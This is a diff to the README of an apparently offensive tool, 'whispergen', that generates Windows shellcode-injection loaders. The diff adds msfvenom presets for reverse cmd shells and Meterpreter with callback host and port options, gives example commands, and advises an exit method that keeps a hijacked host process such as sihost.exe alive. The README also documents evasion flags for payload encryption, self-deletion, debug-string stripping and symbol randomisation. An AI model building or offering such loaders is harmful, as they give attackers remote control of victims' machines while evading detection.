@@ -72,6 +72,34 @@ powershell -ExecutionPolicy Bypass -File .\build.ps1
 python whispergen.py shellcode.bin --name Demo --build
 ```
 
+### Built-in payload presets
+
+If `msfvenom` is on your PATH you can skip the payload file entirely —
+`--preset` renders it for you (needs Metasploit Framework installed):
+
+```bash
+# harmless demos
+python3 whispergen.py --preset messagebox --name Demo
+python3 whispergen.py --preset calc --name Demo
+# reverse shells (callback address is mandatory; --lport defaults to 4444)
+python3 whispergen.py --preset shell_reverse_tcp --lhost 192.168.122.1
+python3 whispergen.py --preset meterpreter_reverse_tcp --lhost 192.168.122.1
+```
+
+| Preset | Payload | Notes |
+|---|---|---|
+| `cmd` | `windows/x64/exec CMD=cmd.exe` | spawns `cmd.exe` (the upstream demo behavior) |
+| `calc` | `windows/x64/exec CMD=calc.exe` | spawns Calculator — visually obvious demo |
+| `messagebox` | `windows/x64/messagebox` | pops a dialog box; no network |
+| `shell_reverse_tcp` | `windows/x64/shell_reverse_tcp` | stageless reverse cmd shell; needs `--lhost` |
+| `meterpreter_reverse_tcp` | `windows/x64/meterpreter_reverse_tcp` | stageless Meterpreter; needs `--lhost` |
+
+All presets hardcode `EXITFUNC=thread`: a payload injected into a hijacked
+host process must never call `ExitProcess`, or it kills the innocent host
+(e.g. `sihost.exe`) when the session ends. `--preset` and a positional
+`PAYLOAD` file are mutually exclusive. The manifest records which preset,
+lhost and lport produced each build.
+
 Output: `Demo\x64\Release\Demo.exe`.
 
 ### What counts as a payload
@@ -85,22 +113,14 @@ as garbage and crashes the target thread.
 ## CLI reference
 
 ```
-python3 whispergen.py PAYLOAD [--encrypt {plain,xor,rc4}] [--name NAME] [--out DIR]
-                     [--sleep MS] [--self-delete] [--strip-dbg]
-                     [--randomize-hash-tokens] [--no-rwx-reuse]
+python3 whispergen.py [PAYLOAD | --preset NAME] [--encrypt {plain,xor,rc4}]
+                     [--name NAME] [--out DIR] [--sleep MS] [--self-delete]
+                     [--strip-dbg] [--randomize-hash-tokens] [--no-rwx-reuse]
                      [--no-hardened-children]
                      [--slot {peb-spare,peb-ppir,teb-tls63}]
-                     [--toolset VER] [--build] [--selftest]
+                     [--toolset VER] [--lhost IP] [--lport PORT]
+                     [--build] [--selftest]
 ```
-
-| Flag | Axis | Effect |
-|---|---|---|
-| `--encrypt xor` *(default)* | behavior | LCG keystream, 16-byte key + 8-byte nonce, in-memory decryptor |
-| `--encrypt rc4` | behavior | standard RC4 over `key\|\|nonce`, in-memory decryptor |
-| `--encrypt plain` | behavior | embed payload unencrypted |
-| `--name` / `--out` | behavior | project + directory name (default `WhisperGen-<4hex>` / `./<name>`) |
-| `--sleep MS` | heuristic | pre-injection delay `MS + rdtsc-jitter` (0 = off) |
-| `--self-delete` | heuristic | `FILE_FLAG_DELETE_ON_CLOSE` on own image; exe removed on exit |
 | `--strip-dbg` | heuristic | disable `_DBG_FORCE` so Release builds emit zero debug strings |
 | `--randomize-hash-tokens` | static | rename every `CRC32B_*` symbol with a per-build 4-hex infix |
 | `--no-rwx-reuse` | static | disable RWX region reuse during target scan |
@@ -109,6 +129,8 @@ python3 whispergen.py PAYLOAD [--encrypt {plain,xor,rc4}] [--name NAME] [--out D
 | `--toolset` | build | MSVC platform toolset, default `v145` (VS2026); `v143` for VS2022 |
 | `--build` | build | invoke `build.ps1` via PowerShell after generation (Windows only) |
 | `--selftest` | test | full-generation verification suite, ignores PAYLOAD |
+| `--preset NAME` | behavior | render payload via msfvenom: `calc`, `cmd`, `messagebox`, `shell_reverse_tcp`, `meterpreter_reverse_tcp` (replaces PAYLOAD file) |
+| `--lhost IP` / `--lport PORT` | behavior | callback address/port for reverse presets (default port 4444) |
 
 Every build also gets fresh project/solution GUIDs and a `build-manifest.json`
 recording tool version, timestamp, template commit, cipher, key/nonce hex,
